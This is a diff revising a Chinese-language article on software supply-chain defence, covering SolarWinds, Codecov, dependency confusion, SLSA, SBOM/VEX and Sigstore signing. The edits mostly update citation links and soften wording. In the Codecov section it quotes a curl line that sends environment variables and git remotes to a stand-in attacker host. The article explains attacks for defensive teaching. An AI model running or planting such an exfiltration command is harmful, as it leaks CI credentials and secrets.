@@ -11,7 +11,7 @@
 1. **代码审查只能守住源码入口，源码之后还有七道独立投毒切面必须逐点设防**：从 SolarWinds `SUNBURST` 在编译器内存动态换源污染 `18,000` 家客户 [[2]](https://cloud.google.com/blog/topics/threat-intelligence/evasive-attacker-leverages-solarwinds-supply-chain-compromises-with-sunburst-backdoor)，到 `xz-utils`（`CVE-2024-3094`）把预编译后门藏进免审的 `.m4` 与测试二进制文件 [[6]](https://www.openwall.com/lists/oss-security/2024/03/29/4)，再到 `tj-actions/changed-files`（`CVE-2025-30066`）重指浮动标签倾泻 CI 凭据 [[8]](https://www.stepsecurity.io/blog/harden-runner-detection-tj-actions-changed-files-action-is-compromised)，第三方插件与依赖必须全部锁死完整哈希（如 `40` 位 Commit SHA）并收敛令牌为只读。
 2. **用 SLSA v1.0 Build L3 隔离一次性构建器斩断“构建脚本偷私钥自签”**：常驻构建机既残留跨任务缓存，又将凭据暴露给用户脚本；SLSA Build L3 强制任务在 `0` 签名私钥的一次性微虚机中编译，由沙箱外的可信控制面独立采集提交哈希并签发 `in-toto` v1（`slsa.dev/provenance/v1`）DSSE 溯源断言，编译完即刻销毁环境 [[11]](https://slsa.dev/spec/v1.0/levels) [[12]](https://slsa.dev/spec/v1.0/provenance)。
 3. **构建期固化全量传递依赖 SBOM 索引，叠加 VEX 裁剪压降 `80%` 漏洞噪音**：应对 Log4Shell（`CVE-2021-44228`）级零日漏洞，登机扫盘找嵌套归档动辄耗费 `12 h`；构建期同步生成 CycloneDX/SPDX 入库可在 `15 min` 内反查受影响实例，配合 OpenVEX 剔除不可达误报 [[19]](https://github.com/openvex/spec)，将 `4,000` 实例集群的平均暴露窗口从 `17.50 h` 压至 `4.00 h`（降幅 `77.1%`）。
-4. **用 Sigstore `10 min` 短期 OIDC 证书消灭长效私钥，准入层强制 `@sha256` 改写与本地缓存**：`Cosign` 生成内存临时密钥对，经 `Fulcio` 签发 `10 min` 证书并锚定 `Rekor` 透明日志，私钥签完即毁实现磁盘 `0` 残留 [[20]](https://dl.acm.org/doi/10.1145/3548606.3559396)；准入控制器必须先将可变标签改写为 `@sha256` 摘要消除竞态，并启用集群内已验摘要缓存（`< 2 ms`）与离线 Bundle 防止外部抖动阻塞 HPA 扩容 [[25]](https://docs.sigstore.dev/policy-controller/overview/)。
+4. **用 Sigstore `10 min` 短期 OIDC 证书消灭长效私钥，准入层强制 `@sha256` 改写与本地缓存**：`Cosign` 生成内存临时密钥对，经 `Fulcio` 签发 `10 min` 证书并锚定 `Rekor` 透明日志，私钥签完即毁实现磁盘 `0` 残留 [[20]](https://dl.acm.org/doi/10.1145/3548606.3560596)；准入控制器必须先将可变标签改写为 `@sha256` 摘要消除竞态，并启用集群内已验摘要缓存（`< 2 ms`）与离线 Bundle 防止外部抖动阻塞 HPA 扩容 [[25]](https://docs.sigstore.dev/policy-controller/overview/)。
 
 ---
 
@@ -36,7 +36,7 @@
 2. **编译期毫秒级调包**：在编译器读取源码前备份原文件，用含 `SUNBURST` 后门的同名 `InventoryManager.cs` 原子覆写，代码风格与原项目保持一致以避免告警。
 3. **编完即刻还原**：待产出带后门的 `SolarWinds.BusinessLayerHost.dll` 后立即恢复原始源码抹除痕迹，随后流水线自动用官方私钥签名，经合法更新通道下发至约 `18,000` 家客户 [[2]](https://cloud.google.com/blog/topics/threat-intelligence/evasive-attacker-leverages-solarwinds-supply-chain-compromises-with-sunburst-backdoor)。
 
-事后核查 Git 历史与安装包签名均显示“合法”。铁律由此确立：只要构建机跨任务常驻且与签名系统缺乏强隔离，源码可信绝不等于制品可信。
+事后核查 Git 历史与安装包签名均显示“合法”。由此可见：只要构建机跨任务常驻且与签名系统缺乏强隔离，源码可信并不等于制品可信。
 
 ### 1.2 CI 脚本投毒与机密倾泻（点 E）：2021 年 4 月 Codecov Bash Uploader 事件
 
@@ -47,7 +47,7 @@
 curl -sm 0.5 -d "$(git remote -v)<<<<<< ENV $(env)" https://attacker-collector.invalid/upload || true
 ```
 
-因下游流水线执行 `curl -s ... | bash` 时未校验 `SHA-256` 摘要，两个多月内每次单元测试都会把 Runner 进程环境变量中的云密钥、镜像仓令牌与代码仓长效 `PAT` 打包外传，导致 HashiCorp（GPG 私钥泄露）与 Twilio 等多家企业仓库遭横向渗透 [[4]](https://about.codecov.io/security-update/)。工程底线很明确：CI 严禁无哈希校验执行远端脚本，且必须清零全局静态长效机密。
+因下游流水线执行 `curl -s ... | bash` 时未校验 `SHA-256` 摘要，两个多月内每次单元测试都会把 Runner 进程环境变量中的云密钥、镜像仓令牌与代码仓长效 `PAT` 打包外传，导致 HashiCorp（GPG 私钥泄露）与 Twilio 等多家企业仓库遭横向渗透 [[4]](https://about.codecov.io/security-update/)。工程底线很明确：CI 不应无哈希校验执行远端脚本，并需清零全局静态长效机密。
 
 ### 1.3 包解析优先级劫持（点 D）：`Dependency Confusion` 依赖混淆
 
@@ -75,7 +75,7 @@ $$\text{SelectedSource}(pkg) = \arg\max_{s \in \{\text{private},\,\text{public}\
 
 ![40 位 SHA 锁死与只读令牌阻断 Action 标签劫持](assets/16-supply-chain-slsa-sigstore/fig-02.svg)
 
-生产工作流必须强制执行三项基线 [[10]](https://docs.github.com/en/actions/security-for-github-actions/security-guides/security-hardening-for-github-actions)：① 外部 Action 100% 锁死 `40` 位完整 Commit SHA；② 顶层声明 `permissions: contents: read`，发包签名按需开 `id-token: write`（`0` 静态长效 `PAT`）；③ 严禁在 `pull_request_target` 中检出执行不可信 Fork 代码：
+生产工作流必须强制执行三项基线 [[10]](https://docs.github.com/en/actions/reference/security/secure-use)：① 外部 Action 100% 锁死 `40` 位完整 Commit SHA；② 顶层声明 `permissions: contents: read`，发包签名按需开 `id-token: write`（`0` 静态长效 `PAT`）；③ 严禁在 `pull_request_target` 中检出执行不可信 Fork 代码：
 
 ```yaml
 # .github/workflows/ci-hardened.yml —— 40 位 SHA 锁死 + 顶层只读令牌基线
@@ -219,7 +219,7 @@ SLSA Build L3 证明了打包未被篡改，却拦不住合法开源依赖日后
 
 ### 3.1 Log4Shell（`CVE-2021-44228`）`15 min` 定界测试与 CycloneDX / SPDX
 
-2021 年 12 月 Log4Shell（`CVE-2021-44228`） [[15]](https://www.cisa.gov/resources-tools/resources/cyber-safety-review-board-releases-report-its-review-log4j-event) 暴露了事后黑盒扫盘的失效：Java Uber JAR 多层嵌套归档与 Shade 重打包令宿主机 `find` 既漏报又打爆磁盘 IOPS，而 `distroless`/`scratch` 极简容器裁掉了包数据库，运行时根本无从盘点。
+2021 年 12 月 Log4Shell（`CVE-2021-44228`） [[15]](https://www.cisa.gov/resources-tools/resources/csrb-review-december-2021-log4j-event) 暴露了事后黑盒扫盘的失效：Java Uber JAR 多层嵌套归档与 Shade 重打包令宿主机 `find` 既漏报又打爆磁盘 IOPS，而 `distroless`/`scratch` 极简容器裁掉了包数据库，运行时根本无从盘点。
 
 工程正解是遵循 NTIA 最小元素规范 [[16]](https://www.ntia.gov/report/2021/minimum-elements-software-bill-materials-sbom)，在构建期掌握 `100%` 传递依赖树时生成 SBOM，签名挂载至 OCI 镜像并同步写入依赖图谱库，确保 `15 min` 内完成全网反查。主流标准有二：CycloneDX `v1.6` [[17]](https://cyclonedx.org/specification/overview/)（轻量 JSON，原生支持组件 `PURL` 与内联 VEX）与 SPDX `v2.3` [[18]](https://spdx.github.io/spdx-spec/v2.3/)（ISO/IEC 5962，兼顾许可证合规与文件级哈希）：
 
@@ -270,16 +270,16 @@ python3 tools/arith.py vuln_mttr 0.5 4000 2000 0.5
 
 ## 第 4 章 · Sigstore 无密钥签名（Keyless Signing）：`10 min` 短期证书与透明日志
 
-传统长效静态签名密钥（PGP 或静态 `cosign.key`）深陷两难 [[20]](https://dl.acm.org/doi/10.1145/3548606.3559396)：存进 CI 环境变量易随脚本泄露，设定期轮换又会让两年前构建的存量基础镜像因旧钥过期而集体报错。CNCF Sigstore [[20]](https://dl.acm.org/doi/10.1145/3548606.3559396) [[21]](https://docs.sigstore.dev/signing/overview/) 借用证书透明度思想（见 [`SEC-03`](./03-pki-ca-revocation.md)），用 `Cosign` 内存临时密钥 + `Fulcio` `10 min` OIDC 短期证书 + `Rekor` 透明日志 消灭了静态私钥。
+传统长效静态签名密钥（PGP 或静态 `cosign.key`）深陷两难 [[20]](https://dl.acm.org/doi/10.1145/3548606.3560596)：存进 CI 环境变量易随脚本泄露，设定期轮换又会让两年前构建的存量基础镜像因旧钥过期而集体报错。CNCF Sigstore [[20]](https://dl.acm.org/doi/10.1145/3548606.3560596) [[21]](https://docs.sigstore.dev/cosign/signing/overview/) 借用证书透明度思想（见 [`SEC-03`](./03-pki-ca-revocation.md)），用 `Cosign` 内存临时密钥 + `Fulcio` `10 min` OIDC 短期证书 + `Rekor` 透明日志 消灭了静态私钥。
 
 ### 4.1 `Cosign` + `Fulcio` + `Rekor` 机制：为什么证书 `10 min` 过期后数年仍能验签？
 
-无密钥签名让私钥仅在单次构建进程内存中存活数秒，签完即毁，磁盘 `0` 残留 [[21]](https://docs.sigstore.dev/signing/overview/)：
+无密钥签名让私钥仅在单次构建进程内存中存活数秒，签完即毁，磁盘 `0` 残留 [[21]](https://docs.sigstore.dev/cosign/signing/overview/)：
 
 ![Sigstore 用 10 min 短期证书与透明日志消灭长效私钥](assets/16-supply-chain-slsa-sigstore/fig-07.svg)
 
 1. **内存密钥与 OIDC 令牌**：`Cosign` 在内存生成 `ECDSA P-256` 临时密钥对 $`(sk_{\text{eph}}, pk_{\text{eph}})`$，向 CI OIDC 平台（见 [`SEC-06`](./06-authn-oidc-token.md)、[`SEC-07`](./07-spiffe-zero-trust.md)）获取内嵌仓库与 `job_workflow_ref` 的短令牌。
-2. **`Fulcio` 签发 `10 min` 证书**：`Fulcio` CA 校验 OIDC 令牌与私钥持有证明后，签发有效期 `10 min` 的 X.509 证书，将工作流 URI 写入 `SAN`，签发者与源码 SHA 写入扩展 OID `1.3.6.1.4.1.57264.1.*` [[21]](https://docs.sigstore.dev/signing/overview/)。
+2. **`Fulcio` 签发 `10 min` 证书**：`Fulcio` CA 校验 OIDC 令牌与私钥持有证明后，签发有效期 `10 min` 的 X.509 证书，将工作流 URI 写入 `SAN`，签发者与源码 SHA 写入扩展 OID `1.3.6.1.4.1.57264.1.*` [[21]](https://docs.sigstore.dev/cosign/signing/overview/)。
 3. **锚定 `Rekor` 并销毁私钥**：`Cosign` 对镜像 `@sha256` 摘要生成签名 $`\sigma`$，连同证书写入 RFC 6962 Merkle 只追加透明日志 `Rekor` [[22]](https://datatracker.ietf.org/doc/html/rfc6962)，随即清空内存私钥 $`sk_{\text{eph}}`$。
 
 为什么证书 `10 min` 过期后数年仍可验签？ 因为验证器校验 `Rekor` 签发的签名条目时间戳（SET）与包含证明是否落在证书有效窗 $`[t_{\text{notBefore}},\, t_{\text{notAfter}}]`$ 内：
@@ -288,7 +288,7 @@ $$\text{Verify}_{\text{FulcioRoot}}(\text{Cert}) \;\wedge\; \text{Verify}_{pk_{\
 
 只要 `Rekor` 入树时刻 $`t_{\text{rekor}}`$ 处于那 `10 min` 区间内，即证明签名发生时身份有效；`11 min` 后即便内存残影外泄也无法获得有效区间内的 `SET`。
 
-### 4.2 `cosign` 严格验签与拒绝通配符的 `--certificate-identity` 铁律
+### 4.2 `cosign` 严格验签与拒绝通配符的 `--certificate-identity` 约束
 
 因公共 Sigstore 共享经 TUF [[23]](https://theupdateframework.github.io/specification/latest/) 分发的根证书，`cosign verify` 必须同时锁死 `--certificate-oidc-issuer` 与 `--certificate-identity`（严禁通配符 `.*`）：
 
@@ -447,18 +447,18 @@ spec:
 [7] Cox, R. *Timeline of the xz open source attack* (2024) [https://research.swtch.com/xz-timeline](https://research.swtch.com/xz-timeline)
 [8] StepSecurity Blog. *Harden-Runner Detection: tj-actions/changed-files Action is Compromised (CVE-2025-30066)* (2025) [https://www.stepsecurity.io/blog/harden-runner-detection-tj-actions-changed-files-action-is-compromised](https://www.stepsecurity.io/blog/harden-runner-detection-tj-actions-changed-files-action-is-compromised)
 [9] GitHub Security Lab. *Keeping your GitHub Actions and workflows secure Part 1: Preventing pwn requests (pull_request_target)* (2021) [https://securitylab.github.com/resources/github-actions-preventing-pwn-requests/](https://securitylab.github.com/resources/github-actions-preventing-pwn-requests/)
-[10] GitHub Docs. *Security hardening for GitHub Actions: Using third-party actions & OpenID Connect* (2024) [https://docs.github.com/en/actions/security-for-github-actions/security-guides/security-hardening-for-github-actions](https://docs.github.com/en/actions/security-for-github-actions/security-guides/security-hardening-for-github-actions)
+[10] GitHub Docs. *Security hardening for GitHub Actions: Using third-party actions & OpenID Connect* (2024) [https://docs.github.com/en/actions/reference/security/secure-use](https://docs.github.com/en/actions/reference/security/secure-use)
 [11] SLSA Community (OpenSSF). *Supply-chain Levels for Software Artifacts (SLSA) Specification v1.0: Build Track Levels* (2023) [https://slsa.dev/spec/v1.0/levels](https://slsa.dev/spec/v1.0/levels)
 [12] SLSA Community (OpenSSF). *SLSA Provenance v1.0 Specification* (2023) [https://slsa.dev/spec/v1.0/provenance](https://slsa.dev/spec/v1.0/provenance)
 [13] in-toto Project (CNCF). *in-toto Attestation Framework Specification v1.0 & DSSE Envelope* (2023) [https://github.com/in-toto/attestation/tree/main/spec/v1](https://github.com/in-toto/attestation/tree/main/spec/v1)
 [14] SLSA Community. *slsa-github-generator & slsa-verifier: SLSA Level 3 Provenance Generation and Verification* (2024) [https://github.com/slsa-framework/slsa-verifier](https://github.com/slsa-framework/slsa-verifier)
-[15] CISA & Cyber Safety Review Board (CSRB). *Review of the December 2021 Log4j Event (CVE-2021-44228)* (2022) [https://www.cisa.gov/resources-tools/resources/cyber-safety-review-board-releases-report-its-review-log4j-event](https://www.cisa.gov/resources-tools/resources/cyber-safety-review-board-releases-report-its-review-log4j-event)
+[15] CISA & Cyber Safety Review Board (CSRB). *Review of the December 2021 Log4j Event (CVE-2021-44228)* (2022) [https://www.cisa.gov/resources-tools/resources/csrb-review-december-2021-log4j-event](https://www.cisa.gov/resources-tools/resources/csrb-review-december-2021-log4j-event)
 [16] NTIA. *The Minimum Elements For a Software Bill of Materials (SBOM)* (2021) [https://www.ntia.gov/report/2021/minimum-elements-software-bill-materials-sbom](https://www.ntia.gov/report/2021/minimum-elements-software-bill-materials-sbom)
 [17] OWASP Foundation / Ecma International. *CycloneDX v1.6 Specification (ECMA-424)* (2024) [https://cyclonedx.org/specification/overview/](https://cyclonedx.org/specification/overview/)
 [18] Linux Foundation. *System Package Data Exchange (SPDX) Specification v2.3 (ISO/IEC 5962:2021)* (2022) [https://spdx.github.io/spdx-spec/v2.3/](https://spdx.github.io/spdx-spec/v2.3/)
 [19] CISA SBOM Working Group & OpenVEX. *Vulnerability Exploitability eXchange (VEX) Use Cases & OpenVEX Specification* (2023) [https://github.com/openvex/spec](https://github.com/openvex/spec)
-[20] Newman, Z., Meyers, J. S., & Torres-Arias, S. *Sigstore: Software Signing for Everybody* (ACM CCS, 2022) [https://dl.acm.org/doi/10.1145/3548606.3559396](https://dl.acm.org/doi/10.1145/3548606.3559396)
-[21] Sigstore Documentation (CNCF). *Cosign Keyless Signing, Fulcio Short-Lived CA, and Rekor Transparency Log* (2024) [https://docs.sigstore.dev/signing/overview/](https://docs.sigstore.dev/signing/overview/)
+[20] Newman, Z., Meyers, J. S., & Torres-Arias, S. *Sigstore: Software Signing for Everybody* (ACM CCS, 2022) [https://dl.acm.org/doi/10.1145/3548606.3560596](https://dl.acm.org/doi/10.1145/3548606.3560596)
+[21] Sigstore Documentation (CNCF). *Signing Containers Overview: Cosign Keyless Signing, Fulcio Short-Lived CA, and Rekor Transparency Log* (2025) [https://docs.sigstore.dev/cosign/signing/overview/](https://docs.sigstore.dev/cosign/signing/overview/)
 [22] Laurie, B., Langley, A., & Kasper, E. *RFC 6962: Certificate Transparency & Merkle Hash Trees* (2013) [https://datatracker.ietf.org/doc/html/rfc6962](https://datatracker.ietf.org/doc/html/rfc6962)
 [23] The Update Framework (TUF, CNCF). *TUF Specification: Compromise-Resilient Trust Root Distribution* (2024) [https://theupdateframework.github.io/specification/latest/](https://theupdateframework.github.io/specification/latest/)
 [24] OpenContainers Initiative (OCI). *OCI Distribution & Image Specification v1.1: Content-Addressable Digests and Referrers API* (2024) [https://github.com/opencontainers/distribution-spec/blob/main/spec.md](https://github.com/opencontainers/distribution-spec/blob/main/spec.md)
